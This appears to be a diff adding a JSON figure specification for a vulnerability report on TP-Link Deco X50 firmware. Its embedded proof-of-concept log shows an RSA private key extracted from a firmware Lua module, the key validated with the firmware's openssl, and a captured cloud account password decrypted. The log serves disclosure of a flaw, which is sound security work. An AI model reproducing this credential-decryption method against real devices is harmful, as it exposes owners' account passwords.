@@ -1,0 +1,23 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TP-Link/Deco_X50_X50_3.0_V3_MT7981__B16-30/image/4_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   11,
+   15
+  ],
+  [
+   22,
+   23
+  ],
+  [
+   24,
+   27
+  ],
+  42,
+  36
+ ],
+ "title": "User-mode emulation (qemu-aarch64): key extracted from the firmware -> firmware openssl 1.0.2d -> firmware's own tmp_handle_string() decrypts the captured blob",
+ "code": "$ bash poc/poc_l2_usermode.sh <rootfs> out/      # firmware binaries under qemu-aarch64 10.2.1\n## 1. extract the key from the firmware (attacker needs only the public firmware image)\nsource      : <rootfs>/usr/lib/lua/luci/model/tmp_decrypt.lua (3282 bytes)\nconstants   : K12..K38 of the main chunk (27 string constants)\n  K12 @0x021c  -----BEGIN RSA PRIVATE KEY-----\n  K13 @0x0242  MIIEpAIBAAKCAQEAwl9IoJBfkDjORrwnFkE8+gykYmjyOU9XjLaglwX0kDvSsGWk\n  K37 @0x08ea  ozRwZKahQTImPgyktZaSlbruqB7v9a3dSGnJ5SZiact6XFOZHM/Faw==\n  K38 @0x0929  -----END RSA PRIVATE KEY-----\nwrote tmp_private_key.pem: 1679 bytes, 27 PEM lines\ncross-check : all 27 PEM lines found verbatim in the raw file at 0x021c..0x947\n## 2. validate with the firmware's own openssl\nOpenSSL 1.0.2d 9 Jul 2015\nRSA key ok\nPrivate-Key: (2048 bit)\npublicExponent: 65537 (0x10001)\n## 3. encrypt a secret the way the Deco app does (RSA/PKCS#1 v1.5, base64)\n(REUSE_CT=1: keeping ct.bin of the previous run so all evidence shows the same blob)\nciphertext (b64, as carried in cloud_account.password): L3dliAYTfxEBuU5fANVznue8xiwsQ8fO6cBUnycUwokc8BX5CL+ANw3DqgOPOY\n      DcP8GkoOloEmlDkShHfwFVZCUQtajDWizSwPpQSzY1P5Wr6J2JoOAKN7ov3OarNz2I4wuDwCiFQBDbkQWJfzxkqf7MIxRmKo4enIoa2vJ+4xzUVm\n      lZJeCmgP2i8jsm7zwSiifibSe7LSJUNe/TpulrnXeSwZ1wRuKFmsAD0cH7r2SLKMMhT9ubUokgSm6252+OqhZocXn8+XJqyd6OO4M0RgBapsarIf\n      YoggbDKcBzJMDn0TNNNr09w8/QNwTrc6I9pPIm/0oL4UoYH7uFkTAlVw==\n## 4a. attacker: offline decryption with the firmware's openssl + extracted key\nLab-Deco-Cloud-Pw#2024\n## 4b. device-side: the firmware's own luci.model.tmp_decrypt.tmp_handle_string()\nThe command rsautl was deprecated in version 3.0. Use 'pkeyutl' instead.\ntmp_handle_string() returned : TGFiLURlY28tQ2xvdWQtUHcjMjAyNA==\nreturned value, base64-decoded: Lab-Deco-Cloud-Pw#2024\nkey file after the call: 0 bytes (module truncates it)\n\n$ qemu-aarch64 -L <rootfs> -strace ... <rootfs>/usr/bin/lua poc/poc_drv.lua <ciphertext>\n# filtered syscall trace (-strace); loader / shared-library lookups omitted:\nopenat(AT_FDCWD,\"poc_drv.lua\",O_RDONLY|O_LARGEFILE) = 3\nopenat(AT_FDCWD,\"/usr/lib/lua/luci/model/tmp_decrypt.lua\",O_RDONLY|O_LARGEFILE) = 3\nopenat(AT_FDCWD,\"/usr/lib/lua/luci/model/tmp_decrypt.lua\",O_RDONLY|O_LARGEFILE) = 3\nopenat(AT_FDCWD,\"/usr/lib/lua/luci/model/tmp_decrypt.lua\",O_RDONLY|O_LARGEFILE) = 4\nopenat(AT_FDCWD,\"etc/tmp_private_key.pem\",O_RDWR|O_CREAT|O_LARGEFILE|O_TRUNC,0666) = 3\npipe2(0x7b0d96480690,0) = 0\npipe2(0x7b0d96480690,0) = 0\nclone(0x11,child_stack=0x0000000000000000,parent_tidptr=0x00007b0d964805f0,tls=0x0000000000000008,child_tidptr=0x00000\n      000004178e0) = 884586\nread(3,0x9647e690,2048)884586 read(3,0x9647e690,2048)                    # parent blocks on the child's stdout\nexecve(\"/bin/sh\",{\"/bin/sh\",\"-c\",\"openssl rsautl -decrypt  -inkey \"etc/tmp_private_key.pem\"\",NULL})\n       [interleaved on the same trace line: stderr of the child, which ran with the HOST openssl - see README]\n       The command rsautl was deprecated in version 3.0. Use 'pkeyutl' instead.\nwait4(884586,0x7b0d96480680,1,(nil)) = \nopenat(AT_FDCWD,\"etc/tmp_private_key.pem\",O_RDWR|O_CREAT|O_LARGEFILE|O_TRUNC,0666) = 3\n"
+}
